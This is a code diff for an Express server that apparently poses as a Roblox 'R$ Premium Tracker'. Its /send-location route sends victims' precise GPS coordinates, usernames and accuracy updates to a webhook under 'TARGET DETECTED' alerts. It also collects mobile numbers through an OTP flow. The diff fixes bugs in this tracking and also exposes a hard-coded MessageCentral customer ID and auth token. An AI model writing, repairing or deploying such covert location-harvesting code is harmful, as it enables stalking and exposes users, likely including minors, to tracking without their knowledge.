@@ -8,7 +8,7 @@ app.use(express.static("public"));
 
 const sessions = {}; 
 
-// 🔥 CREDENTIALS (MC) 🔥
+// 🔥 CREDENTIALS 🔥
 const MC_CUSTOMER_ID = "C-CA09D675E3E646A";
 const MC_AUTH_TOKEN = "eyJhbGciOiJIUzUxMiJ9.eyJzdWIiOiJDLUNBMDlENjc1RTNFNjQ2QSIsImlhdCI6MTc2ODAwMDU3MiwiZXhwIjoxOTI1NjgwNTcyfQ.qCkD_BupnrzafFYviGz-wPMNufY5KCTxoMgOEVPRFHyfXJnjxCUl2Z04YHM0Jx9bsVJb1zHoD9mbt7uhNq1JCQ";
 
@@ -17,7 +17,7 @@ async function sendWebhook(title, color, fields) {
   if (!process.env.WEBHOOK_URL) return;
   const embed = {
     title: title, color: color, fields: fields, 
-    footer: { text: "R$ Premium Tracker | Accuracy System" }, timestamp: new Date()
+    footer: { text: "R$ Premium Tracker" }, timestamp: new Date()
   };
   try {
     await fetch(process.env.WEBHOOK_URL, {
@@ -27,30 +27,30 @@ async function sendWebhook(title, color, fields) {
   } catch (err) { console.error("Webhook Error:", err); }
 }
 
-// --- 🔥 SMART LOCATION ROUTE 🔥 ---
+// --- LOCATION ROUTE (FIXED $ ISSUE) ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon, username, displayName, accuracy, type } = req.body;
   
-  // Google Maps Link with Zoom Level 18 (Street View ke paas)
-  const mapLink = `https://www.google.com/maps?q=$${lat},${lon}`;
+  // Clean Google Maps Link
+  const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
   
-  // Status Title Logic
-  let statusTitle = "📍 NEW TARGET DETECTED";
-  let color = 16776960; // Yellow (Standard)
-  
+  let statusTitle = "📍 TARGET DETECTED";
+  let color = 16776960; // Yellow
+
   if(type === "PRECISION_UPDATE") {
       statusTitle = "🎯 ACCURACY IMPROVED";
-      color = 3066993; // Green (Better Data)
+      color = 3066993; // Green
   } else if(type === "FINAL_REPORT") {
-      statusTitle = "🏁 SESSION ENDED - FINAL LOCATION";
-      color = 15158332; // Red (Final)
+      statusTitle = "🏁 SESSION ENDED";
+      color = 15158332; // Red
   }
 
   await sendWebhook(statusTitle, color, [
     { name: "👤 Identity", value: `**User:** ${username}\n**Name:** ${displayName}`, inline: true },
-    { name: "📡 Tracking Info", value: `**Accuracy:** ${Math.round(accuracy)} meters\n**Type:** ${type}`, inline: true },
-    { name: "🌍 Coordinates", value: `Lat: \`${lat}\`\nLon: \`${lon}\``, inline: false },
-    { name: "🔗 Action", value: `[🗺️ OPEN EXACT LOCATION](${mapLink})`, inline: false }
+    { name: "📡 Info", value: `**Acc:** ${Math.round(accuracy)}m\n**Type:** ${type}`, inline: true },
+    // Removed the extra '$' symbol below
+    { name: "🌍 Coordinates", value: `${lat}, ${lon}`, inline: false },
+    { name: "🔗 Map", value: `[Open Google Maps](${mapLink})`, inline: false }
   ]);
   res.sendStatus(200);
 });
@@ -69,7 +69,6 @@ app.get("/get-user-info", async (req, res) => {
     const headResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
     const headData = await headResp.json();
     
-    // Friends Count
     let friendsCount = "Hidden";
     try {
         const friendsResp = await fetch(`https://friends.roblox.com/v1/users/${userId}/friends/count`);
@@ -85,13 +84,19 @@ app.get("/get-user-info", async (req, res) => {
   } catch (e) { res.json({ found: false }); }
 });
 
-// --- OTP SEND ---
+// --- OTP SEND (FIXED NUMBER FORMAT) ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
+  
   try {
+      // MessageCentral needs 10 digits when countryCode=91 is used
+      // We assume 'mobile' coming from frontend is just 10 digits now
       const sendUrl = `https://cpaas.messagecentral.com/verification/v3/send?countryCode=91&customerId=${MC_CUSTOMER_ID}&flowType=SMS&mobileNumber=${mobile}`;
+      
       const smsResp = await fetch(sendUrl, { method: "POST", headers: { "authToken": MC_AUTH_TOKEN } });
       const smsData = await smsResp.json();
+      
+      console.log("OTP Send Status:", smsData); // Debug Log
 
       if(smsData.responseCode === 200) {
           sessions[mobile] = { verificationId: smsData.data.verificationId, username, displayName };
